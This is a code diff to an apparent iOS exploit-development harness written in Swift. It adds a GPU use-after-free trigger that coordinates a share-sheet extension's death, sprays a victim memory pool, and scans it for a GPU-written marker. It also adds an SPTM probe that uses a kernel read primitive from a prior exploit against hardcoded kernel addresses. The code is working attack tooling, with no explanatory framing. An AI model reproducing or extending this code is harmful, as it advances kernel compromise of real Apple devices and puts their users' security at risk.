@@ -326,6 +326,7 @@ final class GPURaceHarness: ObservableObject {
             return
         }
         gpu_canary_reset(base)
+        gpu_canary_set(base, 9, 2) // 0.4 s canary path
         emit("shared \(path)")
 
         let lockPath = appGroupLockFile()
@@ -420,6 +421,228 @@ final class GPURaceHarness: ObservableObject {
             gpu_canary_unmap(base)
             DispatchQueue.main.async { self.running = false }
         }
+    }
+
+    // B0: gate and target are both app-group files; validates the split.
+    func runUAFShared() { runUAF(mode: 0) }
+
+    // B1: target is client-only anonymous; freed at client death, then the
+    // host allocates a victim pool and scans it for the marker.
+    func runUAFFreed() { runUAF(mode: 1) }
+
+    private func runUAF(mode: UInt32) {
+        guard !running else { return }
+        running = true
+        lines.removeAll()
+
+        guard let gatePath = appGroupFile() else {
+            emit("ERROR: app group container unavailable (group entitlement not granted)")
+            running = false
+            return
+        }
+        unlink(gatePath)
+        guard let gate = gpu_canary_map(gatePath) else {
+            emit("ERROR: mmap failed \(gatePath)")
+            running = false
+            return
+        }
+        gpu_canary_reset(gate)
+        gpu_canary_set(gate, 9, mode)
+        emit("mode \(mode) gate \(gatePath)")
+
+        var sharedTarget: UnsafeMutableRawPointer? = nil
+        if mode == 0 {
+            guard let tp = appGroupTargetFile() else {
+                emit("ERROR: no target path")
+                gpu_canary_unmap(gate); running = false; return
+            }
+            unlink(tp)
+            guard let tb = gpu_canary_map(tp) else {
+                emit("ERROR: target mmap failed \(tp)")
+                gpu_canary_unmap(gate); running = false; return
+            }
+            gpu_canary_reset(tb)
+            sharedTarget = tb
+            emit("target \(tp) shared")
+        } else {
+            emit("target anonymous; freed at client death")
+        }
+
+        let lockPath = appGroupLockFile()
+        let lockFd: Int32
+        if let lp = lockPath {
+            lockFd = lp.withCString { open($0, O_CREAT | O_RDWR, 0o644) }
+        } else {
+            lockFd = -1
+        }
+        emit("lock \(lockPath ?? "unavailable") fd=\(lockFd)")
+
+        DispatchQueue.main.async { [weak self] in
+            guard let self else { return }
+            guard let scene = UIApplication.shared.connectedScenes
+                    .compactMap({ $0 as? UIWindowScene }).first,
+                  let root = scene.keyWindow?.rootViewController else {
+                self.emit("ERROR: no presenter for share sheet")
+                gpu_canary_unmap(gate)
+                if let t = sharedTarget { gpu_canary_unmap(t) }
+                self.running = false
+                return
+            }
+            let vc = UIActivityViewController(activityItems: ["gpu"], applicationActivities: nil)
+            vc.completionWithItemsHandler = { _, _, _, _ in
+                self.emit("share sheet dismissed")
+            }
+            root.present(vc, animated: true)
+        }
+
+        work.async { [weak self] in
+            guard let self else { return }
+            let start = self.nowNs()
+            var submitted = false
+            while self.nowNs() - start < 30_000_000_000 {
+                if gpu_canary_get(gate, 5) != 0 { submitted = true; break }
+                usleep(10_000)
+            }
+            self.emit("submitted=\(submitted ? 1 : 0) helper_ready=\(gpu_canary_get(gate, 6)) pid=\(gpu_canary_get(gate, 8))")
+            if !submitted {
+                self.emit("VERDICT: INVALID — extension never submitted")
+                if lockFd >= 0 { close(lockFd) }
+                gpu_canary_unmap(gate)
+                if let t = sharedTarget { gpu_canary_unmap(t) }
+                DispatchQueue.main.async { self.running = false }
+                return
+            }
+
+            var dead = false
+            if lockFd >= 0 {
+                let lockStart = self.nowNs()
+                while self.nowNs() - lockStart < 10_000_000_000 {
+                    if flock(lockFd, LOCK_EX | LOCK_NB) == 0 { dead = true; break }
+                    usleep(5_000)
+                }
+                self.emit("lock released=\(dead ? 1 : 0) +\(self.ms(self.nowNs() - lockStart)) ms after submitted")
+            }
+            let deathNs = self.nowNs()
+            if !dead {
+                self.emit("WARN: lock not observed; using 0.8s fallback")
+            }
+
+            let poolSize = 64 * 1024 * 1024
+            var pool: UnsafeMutableRawPointer? = nil
+            if mode == 1 {
+                pool = mmap(nil, poolSize, PROT_READ | PROT_WRITE,
+                            MAP_PRIVATE | MAP_ANON, -1, 0)
+                if let p = pool {
+                    memset(p, 0x41, poolSize)
+                    self.emit("victim pool \(poolSize / (1024 * 1024)) MB filled")
+                } else {
+                    self.emit("ERROR: victim pool mmap failed")
+                }
+            }
+
+            // Keep the gate spin short; 2 s+ trips the GPU firmware lockup.
+            let elapsed = self.nowNs() - deathNs
+            if elapsed < 400_000_000 {
+                usleep(useconds_t((400_000_000 - elapsed) / 1000))
+            }
+            gpu_canary_set(gate, 1, 1)
+            self.emit("go +\(self.ms(self.nowNs() - deathNs)) ms after death")
+
+            let pollStart = self.nowNs()
+            while self.nowNs() - pollStart < 5_000_000_000 {
+                if gpu_canary_get(gate, 3) != 0 { break }
+                usleep(2_000)
+            }
+
+            let started = gpu_canary_get(gate, 0)
+            let done = gpu_canary_get(gate, 3)
+            let timeout = gpu_canary_get(gate, 4)
+            let exitCode = gpu_canary_get(gate, 7)
+
+            if mode == 0 {
+                let m = gpu_canary_get(sharedTarget!, 0)
+                self.emit("RESULT started=\(started) done=\(done) timeout=\(timeout) helper_exit=\(exitCode) target=0x\(String(m, radix: 16))")
+                if m == 0xdeadbeef {
+                    self.emit("VERDICT: SPLIT TARGET RECEIVED WRITE — second-buffer translation survived")
+                } else if done == 0 {
+                    self.emit("VERDICT: INCONCLUSIVE — kernel did not complete")
+                } else {
+                    self.emit("VERDICT: NO TARGET WRITE — split-buffer path failed")
+                }
+            } else {
+                var found = false
+                var foundAt = -1
+                if let p = pool {
+                    let count = poolSize / 4
+                    let words = p.bindMemory(to: UInt32.self, capacity: count)
+                    for i in 0..<count {
+                        if words[i] == 0xdeadbeef {
+                            found = true
+                            foundAt = i * 4
+                            break
+                        }
+                    }
+                }
+                self.emit("RESULT started=\(started) done=\(done) timeout=\(timeout) helper_exit=\(exitCode) marker_in_pool=\(found ? 1 : 0) at=\(foundAt)")
+                if found {
+                    self.emit("VERDICT: UAF FIRED — GPU wrote into the host's post-death allocation at pool +\(foundAt)")
+                } else if done == 0 {
+                    self.emit("VERDICT: INCONCLUSIVE — kernel did not complete (GPU reset/lockup)")
+                } else {
+                    self.emit("VERDICT: NO UAF MARKER — target page not reused/pinned or translation lost")
+                }
+            }
+
+            if let p = pool { munmap(p, poolSize) }
+            if let t = sharedTarget { gpu_canary_unmap(t) }
+            if lockFd >= 0 { close(lockFd) }
+            gpu_canary_unmap(gate)
+            DispatchQueue.main.async { self.running = false }
+        }
+    }
+
+    // Parallel hardening feasibility probe: can the kernel R/W read the
+    // SPTM image/context table at all? If it panics, SPTM memory is isolated.
+    func probeSPTM() {
+        guard !running else { return }
+        running = true
+        lines.removeAll()
+        emit("SPTM probe: kernel R/W ...")
+
+        let mgr = laramgr.shared
+        guard mgr.dsready else {
+            emit("SPTM probe: kernel R/W not ready — run the exploit first")
+            running = false
+            return
+        }
+
+        let bases: [(String, UInt64)] = [
+            ("panic", 0xfffffff00eff4000),
+            ("link",  0xfffffff027004000)
+        ]
+        for (name, base) in bases {
+            let head = ds_kread64(base)
+            emit("\(name) base 0x\(String(base, radix: 16)) head=0x\(String(head, radix: 16))")
+            let gVar = base + 0x81dd0
+            let g = ds_kread64(gVar)
+            emit("\(name) G* 0x\(String(gVar, radix: 16)) -> 0x\(String(g, radix: 16))")
+            if g > 0xffff000000000000 {
+                let lock = ds_kread64(g + 0x60)
+                let desc = ds_kread64(g + 0x78)
+                let table = ds_kread64(g + 0xb0)
+                emit("\(name) G+0x60=0x\(String(lock, radix: 16)) G+0x78=0x\(String(desc, radix: 16)) G+0xb0=0x\(String(table, radix: 16))")
+            }
+        }
+        emit("SPTM probe done — if the device rebooted, SPTM memory is not kernel-readable")
+        running = false
+    }
+
+    private func appGroupTargetFile() -> String? {
+        guard let dir = FileManager.default.containerURL(
+            forSecurityApplicationGroupIdentifier: "group.com.roooot.lara.AMZ9N7PASY") else {
+            return nil
+        }
+        return dir.appendingPathComponent("gpu_canary_target.bin").path
     }
 
     private func appGroupLockFile() -> String? {
